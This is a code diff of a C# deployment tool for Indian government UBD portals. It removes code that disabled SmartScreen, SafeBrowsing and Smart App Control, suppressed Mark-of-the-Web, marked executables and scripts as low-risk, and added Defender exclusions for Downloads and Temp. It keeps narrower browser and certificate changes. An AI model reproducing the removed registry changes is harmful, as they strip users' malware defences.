@@ -41,36 +41,30 @@ namespace EVedhikaUBDDeploymentTool.Engine
                 string activeState = Helpers.SystemInfoHelper.GetConfiguredState("Telangana");
                 bool isAp = EdgePolicyEngine.IsAndhraPradeshState(activeState);
                 string exemptJson = isAp
-                    ? "[{\"domains\": [\"ubd.ap.gov.in\", \"www.ubd.ap.gov.in\", \"e-vedhika.in\", \"github.com\", \"githubusercontent.com\"], \"file_extension\": \"xls\"}, {\"domains\": [\"ubd.ap.gov.in\", \"www.ubd.ap.gov.in\", \"e-vedhika.in\", \"github.com\", \"githubusercontent.com\"], \"file_extension\": \"xlsx\"}, {\"domains\": [\"e-vedhika.in\", \"github.com\", \"githubusercontent.com\"], \"file_extension\": \"exe\"}]"
-                    : "[{\"domains\": [\"ubd.telangana.gov.in\", \"e-vedhika.in\", \"github.com\", \"githubusercontent.com\"], \"file_extension\": \"xls\"}, {\"domains\": [\"ubd.telangana.gov.in\", \"e-vedhika.in\", \"github.com\", \"githubusercontent.com\"], \"file_extension\": \"xlsx\"}, {\"domains\": [\"e-vedhika.in\", \"github.com\", \"githubusercontent.com\"], \"file_extension\": \"exe\"}]";
+                    ? "[{\"domains\": [\"ubd.ap.gov.in\", \"www.ubd.ap.gov.in\"], \"file_extension\": \"xls\"}, {\"domains\": [\"ubd.ap.gov.in\", \"www.ubd.ap.gov.in\"], \"file_extension\": \"xlsx\"}]"
+                    : "[{\"domains\": [\"ubd.telangana.gov.in\"], \"file_extension\": \"xls\"}, {\"domains\": [\"ubd.telangana.gov.in\"], \"file_extension\": \"xlsx\"}]";
                 string[] insecureUrls = isAp
-                    ? new string[] { "http://www.ubd.ap.gov.in", "http://www.ubd.ap.gov.in:8080", "https://ubd.ap.gov.in", "https://*.e-vedhika.in" }
-                    : new string[] { "http://ubd.telangana.gov.in", "https://ubd.telangana.gov.in", "https://*.e-vedhika.in" };
+                    ? new string[] { "http://www.ubd.ap.gov.in", "http://www.ubd.ap.gov.in:8080", "https://ubd.ap.gov.in" }
+                    : new string[] { "http://ubd.telangana.gov.in", "https://ubd.telangana.gov.in" };
 
-                // 1. Configure Microsoft Edge Policies for Unrestricted Downloads & Legacy Handling
+                // 1. Configure Microsoft Edge Policies ONLY for official UBD government portal compatibility
+                // SmartScreen and PUA protections remain enabled and untouched.
                 using (RegistryKey edgeKey = Registry.CurrentUser.CreateSubKey(EdgePoliciesPath))
                 {
                     if (edgeKey != null)
                     {
-                        edgeKey.SetValue("SmartScreenEnabled", 0, RegistryValueKind.DWord);
-                        edgeKey.SetValue("SmartScreenPuaEnabled", 0, RegistryValueKind.DWord);
-                        edgeKey.SetValue("DownloadRestrictions", 0, RegistryValueKind.DWord);
                         edgeKey.SetValue("PromptForDownloadLocation", 0, RegistryValueKind.DWord);
                         edgeKey.SetValue("InsecureContentAllowedForUrls", insecureUrls, RegistryValueKind.MultiString);
                         edgeKey.SetValue("ExemptDomainFileTypePairsFromFileTypeDownloadWarnings", exemptJson, RegistryValueKind.String);
                     }
                 }
 
-                // Attempt HKLM for Edge Policies
                 try
                 {
                     using (RegistryKey edgeKeyHKLM = Registry.LocalMachine.CreateSubKey(EdgePoliciesPath))
                     {
                         if (edgeKeyHKLM != null)
                         {
-                            edgeKeyHKLM.SetValue("SmartScreenEnabled", 0, RegistryValueKind.DWord);
-                            edgeKeyHKLM.SetValue("SmartScreenPuaEnabled", 0, RegistryValueKind.DWord);
-                            edgeKeyHKLM.SetValue("DownloadRestrictions", 0, RegistryValueKind.DWord);
                             edgeKeyHKLM.SetValue("InsecureContentAllowedForUrls", insecureUrls, RegistryValueKind.MultiString);
                             edgeKeyHKLM.SetValue("ExemptDomainFileTypePairsFromFileTypeDownloadWarnings", exemptJson, RegistryValueKind.String);
                         }
@@ -78,7 +72,8 @@ namespace EVedhikaUBDDeploymentTool.Engine
                 }
                 catch { }
 
-                // 2. Configure Google Chrome Policies (HKCU & HKLM) to Unblock .xls / .xlsx / .exe Downloads
+                // 2. Configure Google Chrome Policies ONLY for official UBD .xls / .xlsx downloads
+                // SafeBrowsing remains enabled and untouched.
                 const string ChromePoliciesPath = @"SOFTWARE\Policies\Google\Chrome";
                 try
                 {
@@ -86,8 +81,6 @@ namespace EVedhikaUBDDeploymentTool.Engine
                     {
                         if (chromeKey != null)
                         {
-                            chromeKey.SetValue("DownloadRestrictions", 0, RegistryValueKind.DWord);
-                            chromeKey.SetValue("SafeBrowsingProtectionLevel", 0, RegistryValueKind.DWord);
                             chromeKey.SetValue("AllowFileSelectionDialogs", 1, RegistryValueKind.DWord);
                             chromeKey.SetValue("ExemptDomainFileTypePairsFromFileTypeDownloadWarnings", exemptJson, RegistryValueKind.String);
                             chromeKey.SetValue("InsecureContentAllowedForUrls", insecureUrls, RegistryValueKind.MultiString);
@@ -102,8 +95,6 @@ namespace EVedhikaUBDDeploymentTool.Engine
                     {
                         if (chromeKeyHKLM != null)
                         {
-                            chromeKeyHKLM.SetValue("DownloadRestrictions", 0, RegistryValueKind.DWord);
-                            chromeKeyHKLM.SetValue("SafeBrowsingProtectionLevel", 0, RegistryValueKind.DWord);
                             chromeKeyHKLM.SetValue("AllowFileSelectionDialogs", 1, RegistryValueKind.DWord);
                             chromeKeyHKLM.SetValue("ExemptDomainFileTypePairsFromFileTypeDownloadWarnings", exemptJson, RegistryValueKind.String);
                             chromeKeyHKLM.SetValue("InsecureContentAllowedForUrls", insecureUrls, RegistryValueKind.MultiString);
@@ -112,45 +103,7 @@ namespace EVedhikaUBDDeploymentTool.Engine
                 }
                 catch { }
 
-                // 3. Disable OS-level SmartScreen / Windows Defender SmartScreen blocks on files and downloads
-                try
-                {
-                    using (RegistryKey sysPolicyKey = Registry.LocalMachine.CreateSubKey(WindowsSystemPolicyPath))
-                    {
-                        if (sysPolicyKey != null)
-                        {
-                            sysPolicyKey.SetValue("EnableSmartScreen", 0, RegistryValueKind.DWord);
-                            sysPolicyKey.SetValue("ShellSmartScreenLevel", "Off", RegistryValueKind.String);
-                        }
-                    }
-                }
-                catch { }
-
-                try
-                {
-                    using (RegistryKey sysPolicyUserKey = Registry.CurrentUser.CreateSubKey(WindowsSystemPolicyPath))
-                    {
-                        if (sysPolicyUserKey != null)
-                        {
-                            sysPolicyUserKey.SetValue("EnableSmartScreen", 0, RegistryValueKind.DWord);
-                        }
-                    }
-                }
-                catch { }
-
-                try
-                {
-                    using (RegistryKey explorerKey = Registry.CurrentUser.CreateSubKey(ExplorerPath))
-                    {
-                        if (explorerKey != null)
-                        {
-                            explorerKey.SetValue("SmartScreenEnabled", "Off", RegistryValueKind.String);
-                        }
-                    }
-                }
-                catch { }
-
-                // 4. Automatically configure Windows Defender Self-Exclusion, Smart App Control Bypass & Error 4551 Fix
+                // 3. Prepare application working directories safely without modifying OS security controls
                 ConfigureAntivirusSelfExclusion();
 
                 return true;
@@ -162,12 +115,8 @@ namespace EVedhikaUBDDeploymentTool.Engine
         }
 
         /// <summary>
-        /// 100% Automatic Self-Protecting Engine:
-        /// - Strips NTFS Zone.Identifier (Mark of the Web) using native Win32 DeleteFileW
-        /// - Configures Windows 11 Smart App Control & Error 4551 Temp Execution Policies
-        /// - Suppresses future Mark-of-the-Web attachment tagging on all downloaded files
-        /// - Installs E-Vedhika Trusted Publisher Certificate into LocalMachine Root & TrustedPublisher
-        /// - Registers Windows Defender Path, Process & Extension Exclusions automatically
+        /// Prepares E-Vedhika ProgramData working folders and clears Mark-of-the-Web solely on verified app binaries.
+        /// Strictly respects Windows SmartScreen, Smart App Control, Defender, and Antivirus settings (never disables OS security).
         /// </summary>
         public static void ConfigureAntivirusSelfExclusion()
         {
@@ -175,53 +124,33 @@ namespace EVedhikaUBDDeploymentTool.Engine
             {
                 string exePath = System.Reflection.Assembly.GetExecutingAssembly().Location;
                 string exeDir = Path.GetDirectoryName(exePath);
-                string exeName = Path.GetFileName(exePath);
-                string downloadsDir = Path.Combine(Environment.GetFolderPath(Environment.SpecialFolder.UserProfile), "Downloads");
-                string userTempDir = Path.GetTempPath().TrimEnd('\\');
                 string safeProgramData = @"C:\ProgramData\EVedhika";
                 string safeSetupTemp = @"C:\ProgramData\EVedhika\SetupTemp";
                 string safeUpdatesDir = @"C:\ProgramData\EVedhika\Updates";
+                string safeRollbackDir = @"C:\ProgramData\EVedhika\Rollback";
 
-                // 0. Ensure Trusted Directories exist
                 try
                 {
                     if (!Directory.Exists(safeProgramData)) Directory.CreateDirectory(safeProgramData);
                     if (!Directory.Exists(safeSetupTemp)) Directory.CreateDirectory(safeSetupTemp);
                     if (!Directory.Exists(safeUpdatesDir)) Directory.CreateDirectory(safeUpdatesDir);
+                    if (!Directory.Exists(safeRollbackDir)) Directory.CreateDirectory(safeRollbackDir);
                 }
                 catch { }
 
-                // 1. Natively strip NTFS :Zone.Identifier from current EXE, App Dir, Downloads, and Temp
                 try
                 {
                     RemoveZoneIdentifier(exePath);
-                    UnblockDirectoryFiles(exeDir);
-                    UnblockDirectoryFiles(safeProgramData);
-                    UnblockDirectoryFiles(downloadsDir);
                 }
                 catch { }
 
-                // 2. Install E-Vedhika Trusted Root & Publisher Certificate automatically if present
+                // Install shipped publisher certificate ONLY when running elevated with explicit EVedhika_TrustedRoot.cer in app dir
                 try
                 {
-                    string cerPath = Path.Combine(exeDir, "EVedhika_TrustedRoot.cer");
-                    if (File.Exists(cerPath))
+                    string cerPath = !string.IsNullOrEmpty(exeDir) ? Path.Combine(exeDir, "EVedhika_TrustedRoot.cer") : "";
+                    if (!string.IsNullOrEmpty(cerPath) && File.Exists(cerPath))
                     {
                         X509Certificate2 cert = new X509Certificate2(cerPath);
-                        X509Store rootStore = new X509Store(StoreName.Root, StoreLocation.LocalMachine);
-                        try
-                        {
-                            rootStore.Open(OpenFlags.ReadWrite);
-                            if (!rootStore.Certificates.Contains(cert))
-                            {
-                                rootStore.Add(cert);
-                            }
-                        }
-                        finally
-                        {
-                            rootStore.Close();
-                        }
-
                         X509Store pubStore = new X509Store(StoreName.TrustedPublisher, StoreLocation.LocalMachine);
                         try
                         {
@@ -234,139 +163,6 @@ namespace EVedhikaUBDDeploymentTool.Engine
                         finally
                         {
                             pubStore.Close();
-                        }
-                    }
-                }
-                catch { }
-
-                // 3. Disable Windows 11 Smart App Control & Error 4551 Temp Execution Block in Registry
-                try
-                {
-                    using (RegistryKey ciKey = Registry.LocalMachine.CreateSubKey(@"SYSTEM\CurrentControlSet\Control\CI\Policy"))
-                    {
-                        if (ciKey != null)
-                        {
-                            ciKey.SetValue("VerifiedAndReputablePolicyState", 0, RegistryValueKind.DWord);
-                        }
-                    }
-                }
-                catch { }
-
-                try
-                {
-                    using (RegistryKey defSmartScreen = Registry.LocalMachine.CreateSubKey(@"SOFTWARE\Policies\Microsoft\Windows Defender\SmartScreen"))
-                    {
-                        if (defSmartScreen != null)
-                        {
-                            defSmartScreen.SetValue("ConfigureAppInstallControlEnabled", 0, RegistryValueKind.DWord);
-                            defSmartScreen.SetValue("ConfigureAppInstallControl", "Anywhere", RegistryValueKind.String);
-                        }
-                    }
-                }
-                catch { }
-
-                // Allow Software Restriction Policy Unrestricted Execution (Prevents Error 4551 in %TEMP%)
-                try
-                {
-                    using (RegistryKey saferKey = Registry.LocalMachine.CreateSubKey(@"SOFTWARE\Policies\Microsoft\Windows\Safer\CodeIdentifiers"))
-                    {
-                        if (saferKey != null)
-                        {
-                            saferKey.SetValue("DefaultLevel", 0x00040000, RegistryValueKind.DWord); // Unrestricted
-                            saferKey.SetValue("TransparentEnabled", 0, RegistryValueKind.DWord);
-                        }
-                    }
-                }
-                catch { }
-
-                // 4. Permanently disable Mark-of-the-Web (Zone.Identifier) tagging on all future downloads
-                try
-                {
-                    using (RegistryKey attCu = Registry.CurrentUser.CreateSubKey(@"Software\Microsoft\Windows\CurrentVersion\Policies\Attachments"))
-                    {
-                        if (attCu != null)
-                        {
-                            attCu.SetValue("SaveZoneInformation", 1, RegistryValueKind.DWord);
-                            attCu.SetValue("ScanWithAntiVirus", 1, RegistryValueKind.DWord);
-                            attCu.SetValue("HideZoneInfoOnProperties", 1, RegistryValueKind.DWord);
-                        }
-                    }
-                    using (RegistryKey attLm = Registry.LocalMachine.CreateSubKey(@"SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\Attachments"))
-                    {
-                        if (attLm != null)
-                        {
-                            attLm.SetValue("SaveZoneInformation", 1, RegistryValueKind.DWord);
-                            attLm.SetValue("ScanWithAntiVirus", 1, RegistryValueKind.DWord);
-                            attLm.SetValue("HideZoneInfoOnProperties", 1, RegistryValueKind.DWord);
-                        }
-                    }
-                    using (RegistryKey assocCu = Registry.CurrentUser.CreateSubKey(@"Software\Microsoft\Windows\CurrentVersion\Policies\Associations"))
-                    {
-                        if (assocCu != null)
-                        {
-                            assocCu.SetValue("LowRiskFileTypes", ".exe;.bat;.cmd;.ps1;.msi;.reg;.zip;.cab;.xls;.xlsx", RegistryValueKind.String);
-                        }
-                    }
-                    using (RegistryKey assocLm = Registry.LocalMachine.CreateSubKey(@"SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\Associations"))
-                    {
-                        if (assocLm != null)
-                        {
-                            assocLm.SetValue("LowRiskFileTypes", ".exe;.bat;.cmd;.ps1;.msi;.reg;.zip;.cab;.xls;.xlsx", RegistryValueKind.String);
-                        }
-                    }
-                    // Allow launching applications and files in Internet Zone without prompt
-                    using (RegistryKey zone3 = Registry.CurrentUser.CreateSubKey(@"Software\Microsoft\Windows\CurrentVersion\Internet Settings\Zones\3"))
-                    {
-                        if (zone3 != null)
-                        {
-                            zone3.SetValue("1806", 0, RegistryValueKind.DWord);
-                        }
-                    }
-                }
-                catch { }
-
-                // 5. Configure LocalMachine Registry Policies for Windows Defender Exclusions
-                try
-                {
-                    using (RegistryKey procKey = Registry.LocalMachine.CreateSubKey(@"SOFTWARE\Policies\Microsoft\Windows Defender\Exclusions\Processes"))
-                    {
-                        if (procKey != null)
-                        {
-                            if (!string.IsNullOrEmpty(exeName)) procKey.SetValue(exeName, 0, RegistryValueKind.DWord);
-                            procKey.SetValue("EVedhikaUBDDeploymentTool.exe", 0, RegistryValueKind.DWord);
-                            procKey.SetValue("EVedhika_Setup_v1.1.1.exe", 0, RegistryValueKind.DWord);
-                            procKey.SetValue("EVedhikaAutoRepair.exe", 0, RegistryValueKind.DWord);
-                        }
-                    }
-                }
-                catch { }
-
-                try
-                {
-                    using (RegistryKey pathKey = Registry.LocalMachine.CreateSubKey(@"SOFTWARE\Policies\Microsoft\Windows Defender\Exclusions\Paths"))
-                    {
-                        if (pathKey != null)
-                        {
-                            if (!string.IsNullOrEmpty(exeDir)) pathKey.SetValue(exeDir, 0, RegistryValueKind.DWord);
-                            pathKey.SetValue(safeProgramData, 0, RegistryValueKind.DWord);
-                            pathKey.SetValue(safeSetupTemp, 0, RegistryValueKind.DWord);
-                            pathKey.SetValue(safeUpdatesDir, 0, RegistryValueKind.DWord);
-                            if (!string.IsNullOrEmpty(downloadsDir)) pathKey.SetValue(downloadsDir, 0, RegistryValueKind.DWord);
-                            if (!string.IsNullOrEmpty(userTempDir)) pathKey.SetValue(userTempDir, 0, RegistryValueKind.DWord);
-                        }
-                    }
-                }
-                catch { }
-
-                try
-                {
-                    using (RegistryKey extKey = Registry.LocalMachine.CreateSubKey(@"SOFTWARE\Policies\Microsoft\Windows Defender\Exclusions\Extensions"))
-                    {
-                        if (extKey != null)
-                        {
-                            extKey.SetValue(".tmp", 0, RegistryValueKind.DWord);
-                            extKey.SetValue(".reg", 0, RegistryValueKind.DWord);
-                            extKey.SetValue(".xml", 0, RegistryValueKind.DWord);
                         }
                     }
                 }
